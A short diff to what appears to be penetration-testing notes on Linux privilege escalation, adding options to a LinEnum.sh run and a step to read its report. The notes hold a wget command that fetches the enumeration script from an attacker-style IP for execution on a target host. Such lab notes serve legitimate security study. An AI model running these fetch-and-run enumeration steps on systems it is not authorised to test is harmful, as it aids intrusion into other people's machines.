@@ -7,7 +7,8 @@
 * `python -m SimpleHTTPServer 80`
 * `wget http://10.10.14.14/LinEnum.sh`
 * `chmod 755 LinEnum.sh`
-* `./LinEnum.sh`
+* `./LinEnum.sh -s -k keyword -r report -e /tmp/ -t`
+* `less /tmp/report-*`
 
 ## linuxprivchecker
 * https://github.com/sleventyeleven/linuxprivchecker
